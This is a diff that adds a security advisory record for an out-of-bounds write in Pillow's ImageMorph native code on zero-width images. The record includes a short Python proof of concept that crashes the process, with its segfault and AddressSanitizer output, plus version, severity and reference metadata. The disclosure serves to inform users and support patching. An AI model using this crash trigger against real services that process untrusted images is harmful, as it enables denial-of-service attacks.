@@ -1,0 +1,212 @@
+advisory_id: GHSA-58r4-6rv3-gfh8
+datasource_id: github_osv/GHSA-58r4-6rv3-gfh8
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-58r4-6rv3-gfh8/GHSA-58r4-6rv3-gfh8.json
+aliases:
+  - CVE-2026-112397
+summary: |
+  Pillow: Out-of-bounds access in _imagingmorph on a zero-width image
+  ### Summary
+  A PPM or PGM file can declare a width of 0, which Pillow accepts, producing an image of size `(0, N)`. Passing that image to `ImageMorph.MorphOp.apply()` makes the native morphology code index a row buffer at `outrow[width - 1]`, which is `outrow[-1]` when the width is 0. The process crashes.
+
+  ### Details
+  The PPM parser reads width and height with no lower-bound check:
+
+  - `src/PIL/PpmImagePlugin.py:119`
+
+  The native `apply()` writes the row edges with no guard that the width is positive:
+
+  - `src/_imagingmorph.c:81` sets `outrow[0] = outrow[width - 1] = 0;`
+
+  `match()` and `get_on_pixels()` use the same edge-indexing pattern.
+
+  ### PoC
+  ```python
+  from PIL import Image, ImageMorph
+
+  # A width-0 image (also producible from a crafted PPM header). apply() indexes
+  # outrow[width - 1] == outrow[-1] in native code.
+  im = Image.new("L", (0, 5))
+  ImageMorph.MorphOp(op_name="dilation4").apply(im)
+  ```
+
+  Run it:
+  ```
+  $ python 03_poc.py
+  Segmentation fault (core dumped)
+  ```
+
+  Observed on a source build of commit `3e2ab96`.
+
+  Under AddressSanitizer:
+  ```
+  ==ERROR: AddressSanitizer: SEGV on unknown address (pc ... in apply)
+      #0 apply   src/_imagingmorph.c:81
+  SUMMARY: AddressSanitizer: SEGV src/_imagingmorph.c:81 in apply
+  ```
+  With width 0 the `outrow[width - 1]` write lands on an unmapped page, so it surfaces as a SEGV pinned to the edge-write line rather than a redzone overflow.
+
+  ### Impact
+  Out-of-bounds write in a C extension. Affects any application that runs a morphology operation on an image opened from untrusted input. Result is a crash and possible memory corruption.
+impacted_packages:
+  - purl: pkg:pypi/pillow
+    affected_versions: vers:pypi/<=12.3.0
+    fixed_versions: vers:pypi/13.0.0
+    affected_packages:
+      - pkg:pypi/pillow@1.0
+      - pkg:pypi/pillow@1.1
+      - pkg:pypi/pillow@1.2
+      - pkg:pypi/pillow@1.3
+      - pkg:pypi/pillow@1.4
+      - pkg:pypi/pillow@1.5
+      - pkg:pypi/pillow@1.6
+      - pkg:pypi/pillow@1.7.0
+      - pkg:pypi/pillow@1.7.1
+      - pkg:pypi/pillow@1.7.2
+      - pkg:pypi/pillow@1.7.3
+      - pkg:pypi/pillow@1.7.4
+      - pkg:pypi/pillow@1.7.5
+      - pkg:pypi/pillow@1.7.6
+      - pkg:pypi/pillow@1.7.7
+      - pkg:pypi/pillow@1.7.8
+      - pkg:pypi/pillow@2.0.0
+      - pkg:pypi/pillow@2.1.0
+      - pkg:pypi/pillow@2.2.0
+      - pkg:pypi/pillow@2.2.1
+      - pkg:pypi/pillow@2.2.2
+      - pkg:pypi/pillow@2.3.0
+      - pkg:pypi/pillow@2.3.1
+      - pkg:pypi/pillow@2.3.2
+      - pkg:pypi/pillow@2.4.0
+      - pkg:pypi/pillow@2.5.0
+      - pkg:pypi/pillow@2.5.1
+      - pkg:pypi/pillow@2.5.2
+      - pkg:pypi/pillow@2.5.3
+      - pkg:pypi/pillow@2.6.0
+      - pkg:pypi/pillow@2.6.1
+      - pkg:pypi/pillow@2.6.2
+      - pkg:pypi/pillow@2.7.0
+      - pkg:pypi/pillow@2.8.0
+      - pkg:pypi/pillow@2.8.1
+      - pkg:pypi/pillow@2.8.2
+      - pkg:pypi/pillow@2.9.0
+      - pkg:pypi/pillow@3.0.0
+      - pkg:pypi/pillow@3.1.0rc1
+      - pkg:pypi/pillow@3.1.0
+      - pkg:pypi/pillow@3.1.1
+      - pkg:pypi/pillow@3.1.2
+      - pkg:pypi/pillow@3.2.0
+      - pkg:pypi/pillow@3.3.0
+      - pkg:pypi/pillow@3.3.1
+      - pkg:pypi/pillow@3.3.2
+      - pkg:pypi/pillow@3.3.3
+      - pkg:pypi/pillow@3.4.0
+      - pkg:pypi/pillow@3.4.1
+      - pkg:pypi/pillow@3.4.2
+      - pkg:pypi/pillow@4.0.0
+      - pkg:pypi/pillow@4.1.0
+      - pkg:pypi/pillow@4.1.1
+      - pkg:pypi/pillow@4.2.0
+      - pkg:pypi/pillow@4.2.1
+      - pkg:pypi/pillow@4.3.0
+      - pkg:pypi/pillow@5.0.0
+      - pkg:pypi/pillow@5.1.0
+      - pkg:pypi/pillow@5.2.0
+      - pkg:pypi/pillow@5.3.0
+      - pkg:pypi/pillow@5.4.0.dev0
+      - pkg:pypi/pillow@5.4.0
+      - pkg:pypi/pillow@5.4.1
+      - pkg:pypi/pillow@6.0.0
+      - pkg:pypi/pillow@6.1.0
+      - pkg:pypi/pillow@6.2.0
+      - pkg:pypi/pillow@6.2.1
+      - pkg:pypi/pillow@6.2.2
+      - pkg:pypi/pillow@7.0.0
+      - pkg:pypi/pillow@7.1.0
+      - pkg:pypi/pillow@7.1.1
+      - pkg:pypi/pillow@7.1.2
+      - pkg:pypi/pillow@7.2.0
+      - pkg:pypi/pillow@8.0.0
+      - pkg:pypi/pillow@8.0.1
+      - pkg:pypi/pillow@8.1.0
+      - pkg:pypi/pillow@8.1.1
+      - pkg:pypi/pillow@8.1.2
+      - pkg:pypi/pillow@8.2.0
+      - pkg:pypi/pillow@8.3.0
+      - pkg:pypi/pillow@8.3.1
+      - pkg:pypi/pillow@8.3.2
+      - pkg:pypi/pillow@8.4.0
+      - pkg:pypi/pillow@9.0.0
+      - pkg:pypi/pillow@9.0.1
+      - pkg:pypi/pillow@9.1.0
+      - pkg:pypi/pillow@9.1.1
+      - pkg:pypi/pillow@9.2.0
+      - pkg:pypi/pillow@9.3.0
+      - pkg:pypi/pillow@9.4.0
+      - pkg:pypi/pillow@9.5.0
+      - pkg:pypi/pillow@10.0.0
+      - pkg:pypi/pillow@10.0.1
+      - pkg:pypi/pillow@10.1.0
+      - pkg:pypi/pillow@10.2.0
+      - pkg:pypi/pillow@10.3.0
+      - pkg:pypi/pillow@10.4.0
+      - pkg:pypi/pillow@11.0.0
+      - pkg:pypi/pillow@11.1.0
+      - pkg:pypi/pillow@11.2.1
+      - pkg:pypi/pillow@11.3.0
+      - pkg:pypi/pillow@12.0.0
+      - pkg:pypi/pillow@12.1.0
+      - pkg:pypi/pillow@12.1.1
+      - pkg:pypi/pillow@12.2.0
+      - pkg:pypi/pillow@12.3.0
+    fixed_packages:
+      - pkg:pypi/pillow@13.0.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/python-pillow/pillow
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/python-pillow/pillow
+        commit: 18f7c0dfee93063c51db6ed0ca8c4da2999dcb64
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.7'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-58r4-6rv3-gfh8/GHSA-58r4-6rv3-gfh8.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-787
+references:
+  - url: https://github.com/python-pillow/Pillow
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/commit/18f7c0dfee93063c51db6ed0ca8c4da2999dcb64
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/releases/tag/13.0.0
+    reference_type:
+    reference_id:
+  - url: https://github.com/python-pillow/Pillow/security/advisories/GHSA-58r4-6rv3-gfh8
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-112397
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-20 20:56:22+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.8'
+  risk_score: '3.9'
